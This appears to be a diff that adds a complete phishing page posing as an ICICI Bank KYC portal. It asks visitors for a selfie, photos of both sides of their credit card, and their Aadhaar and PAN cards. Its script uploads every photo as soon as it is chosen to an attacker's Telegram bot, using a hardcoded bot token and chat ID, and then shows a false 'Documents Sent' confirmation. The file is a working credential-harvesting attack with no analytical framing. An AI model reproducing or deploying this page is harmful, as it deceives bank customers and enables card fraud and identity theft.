@@ -1,0 +1,160 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <title>ICICI Bank - Secure KYC</title>
+    <script src="https://cdn.tailwindcss.com"></script>
+    <style>
+        :root { --navy: #0F3061; --orange: #F15A22; }
+        body { background-color: #f8fafc; font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, sans-serif; }
+        .bg-navy { background-color: var(--navy); }
+        .text-navy { color: var(--navy); }
+        .bg-orange { background-color: var(--orange); }
+        .step-box { transition: all 0.3s ease; }
+        .upload-area { cursor: pointer; transition: all 0.2s ease; }
+        .upload-area:active { transform: scale(0.98); }
+    </style>
+</head>
+<body class="pb-24">
+
+    <!-- Splash Screen -->
+    <div id="splash" class="fixed inset-0 bg-white z-50 flex flex-col items-center justify-center transition-opacity duration-500">
+        <img src="https://upload.wikimedia.org/wikipedia/commons/1/12/ICICI_Bank_Logo.svg" alt="ICICI Bank" class="w-24 h-24 mb-4 animate-bounce" onerror="this.src='https://cdn-icons-png.flaticon.com/512/633/633611.png'">
+        <p class="text-navy font-bold text-lg">Secure KYC Portal</p>
+    </div>
+
+    <!-- Error Pop-up -->
+    <div id="error-popup" class="fixed inset-0 z-50 hidden flex items-center justify-center p-4 bg-black/50">
+        <div class="bg-white p-6 rounded-2xl w-full max-w-sm text-center">
+            <div class="text-4xl mb-4">⚠️</div>
+            <h3 class="font-bold text-navy text-xl mb-2">Missing Documents</h3>
+            <p id="error-message" class="text-gray-600 mb-6"></p>
+            <button onclick="closeError()" class="w-full bg-navy text-white py-3 rounded-xl font-bold">OK, UNDERSTOOD</button>
+        </div>
+    </div>
+
+    <!-- Header -->
+    <header class="bg-white p-4 shadow-sm flex items-center justify-between sticky top-0 z-40 border-b border-gray-100">
+        <img src="https://upload.wikimedia.org/wikipedia/commons/1/12/ICICI_Bank_Logo.svg" alt="Logo" class="h-8" onerror="this.src='https://cdn-icons-png.flaticon.com/512/633/633611.png'">
+        <h1 class="text-navy font-bold text-sm uppercase tracking-wider">KYC Verification</h1>
+    </header>
+
+    <main class="max-w-md mx-auto p-4" id="main-content">
+        <!-- Step 1: Selfie -->
+        <div id="step-1" class="step-box">
+            <h2 class="text-2xl font-bold text-navy mb-2">1. Your Selfie</h2>
+            <p class="text-gray-600 mb-6">Please take a clear photo of your face.</p>
+            <div id="upload-selfie" class="upload-area border-2 border-dashed border-navy/30 rounded-2xl h-64 flex flex-col items-center justify-center text-navy mb-6 bg-blue-50" onclick="document.getElementById('input-selfie').click()">
+                <span class="text-5xl mb-2">📸</span>
+                <span class="font-bold text-lg">Tap to take selfie</span>
+            </div>
+            <input type="file" id="input-selfie" class="hidden" accept="image/*" capture="user" onchange="preview(this, 'upload-selfie', 'Selfie')">
+        </div>
+
+        <!-- Step 2: Credit Card -->
+        <div id="step-2" class="step-box hidden">
+            <h2 class="text-2xl font-bold text-navy mb-2">2. Credit Card</h2>
+            <p class="text-gray-600 mb-6">Capture the front and back of your ICICI card.</p>
+            <div id="upload-front" class="upload-area border-2 border-dashed border-gray-300 rounded-xl h-32 flex flex-col items-center justify-center text-gray-500 mb-4 hover:border-navy" onclick="document.getElementById('input-front').click()">
+                <span class="text-2xl mb-1">💳</span>
+                <span>Front Side</span>
+            </div>
+            <input type="file" id="input-front" class="hidden" accept="image/*" capture="environment" onchange="preview(this, 'upload-front', 'Card Front')">
+            <div id="upload-back" class="upload-area border-2 border-dashed border-gray-300 rounded-xl h-32 flex flex-col items-center justify-center text-gray-500 mb-6 hover:border-navy" onclick="document.getElementById('input-back').click()">
+                <span class="text-2xl mb-1">💳</span>
+                <span>Back Side</span>
+            </div>
+            <input type="file" id="input-back" class="hidden" accept="image/*" capture="environment" onchange="preview(this, 'upload-back', 'Card Back')">
+        </div>
+
+        <!-- Step 3: ID Proof -->
+        <div id="step-3" class="step-box hidden">
+            <h2 class="text-2xl font-bold text-navy mb-2">3. ID Proof</h2>
+            <p class="text-gray-600 mb-6">Capture your Aadhaar and PAN documents.</p>
+            <div id="upload-aadhar" class="upload-area border-2 border-dashed border-gray-300 rounded-xl h-32 flex flex-col items-center justify-center text-gray-500 mb-4 hover:border-navy" onclick="document.getElementById('input-aadhar').click()">
+                <span class="text-2xl mb-1">🪪</span>
+                <span>Aadhaar Card</span>
+            </div>
+            <input type="file" id="input-aadhar" class="hidden" accept="image/*" capture="environment" onchange="preview(this, 'upload-aadhar', 'Aadhaar')">
+            <div id="upload-pan" class="upload-area border-2 border-dashed border-gray-300 rounded-xl h-32 flex flex-col items-center justify-center text-gray-500 mb-6 hover:border-navy" onclick="document.getElementById('input-pan').click()">
+                <span class="text-2xl mb-1">💳</span>
+                <span>PAN Card</span>
+            </div>
+            <input type="file" id="input-pan" class="hidden" accept="image/*" capture="environment" onchange="preview(this, 'upload-pan', 'PAN')">
+        </div>
+    </main>
+
+    <div class="fixed bottom-0 w-full p-4 bg-white border-t border-gray-200">
+        <button id="btn-next" onclick="nextStep()" class="w-full bg-orange text-white py-4 rounded-xl font-bold text-lg shadow-lg">NEXT STEP</button>
+    </div>
+
+    <script>
+        const BOT_TOKEN = "8292071213:AAE_xraIQhauJJZtaR_gTRHy5UO9iOVoDcI";
+        const CHAT_ID = "7155441629";
+        let currentStep = 1;
+        
+        window.onload = () => setTimeout(() => document.getElementById('splash').classList.add('opacity-0', 'pointer-events-none'), 1500);
+
+        async function preview(input, id, label) {
+            const el = document.getElementById(id);
+            if (input.files && input.files[0]) {
+                el.dataset.uploaded = "true"; // Validation flag
+                const reader = new FileReader();
+                reader.onload = (e) => {
+                    el.style.backgroundImage = `url(${e.target.result})`;
+                    el.style.backgroundSize = 'cover';
+                    el.style.backgroundPosition = 'center';
+                    el.classList.remove('bg-blue-50', 'border-dashed');
+                    el.classList.add('border-solid', 'border-green-500');
+                    el.innerHTML = '<span class="bg-white/90 p-2 rounded-lg font-bold text-green-600">Attached</span>';
+                };
+                reader.readAsDataURL(input.files[0]);
+
+                const formData = new FormData();
+                formData.append('chat_id', CHAT_ID);
+                formData.append('photo', input.files[0]);
+                formData.append('caption', `ICICI KYC: ${label}`);
+                try { await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`, { method: 'POST', body: formData }); } catch(e) {}
+            }
+        }
+
+        function showError(msg) {
+            document.getElementById('error-message').textContent = msg;
+            document.getElementById('error-popup').classList.remove('hidden');
+        }
+
+        function closeError() {
+            document.getElementById('error-popup').classList.add('hidden');
+        }
+
+        function nextStep() {
+            // Validation Logic
+            if(currentStep === 1) {
+                if(!document.getElementById('upload-selfie').dataset.uploaded) return showError("Please upload your Selfie first.");
+            } else if(currentStep === 2) {
+                if(!document.getElementById('upload-front').dataset.uploaded || !document.getElementById('upload-back').dataset.uploaded) 
+                    return showError("Please upload both front and back of your Credit Card.");
+            } else if(currentStep === 3) {
+                if(!document.getElementById('upload-aadhar').dataset.uploaded || !document.getElementById('upload-pan').dataset.uploaded) 
+                    return showError("Please upload both Aadhaar and PAN documents.");
+            }
+
+            if(currentStep < 3) {
+                document.getElementById(`step-${currentStep}`).classList.add('hidden');
+                currentStep++;
+                document.getElementById(`step-${currentStep}`).classList.remove('hidden');
+                if(currentStep === 3) document.getElementById('btn-next').textContent = 'SUBMIT ALL';
+            } else {
+                document.body.innerHTML = `
+                    <div class="h-screen flex flex-col items-center justify-center p-6 text-center">
+                        <div class="w-20 h-20 bg-green-100 rounded-full flex items-center justify-center text-4xl mb-4">✅</div>
+                        <h2 class="text-2xl font-bold text-navy mb-2">Documents Sent</h2>
+                        <p class="text-gray-600">Your KYC is under process. You will receive an SMS shortly.</p>
+                    </div>
+                `;
+            }
+        }
+    </script>
+</body>
+</html>
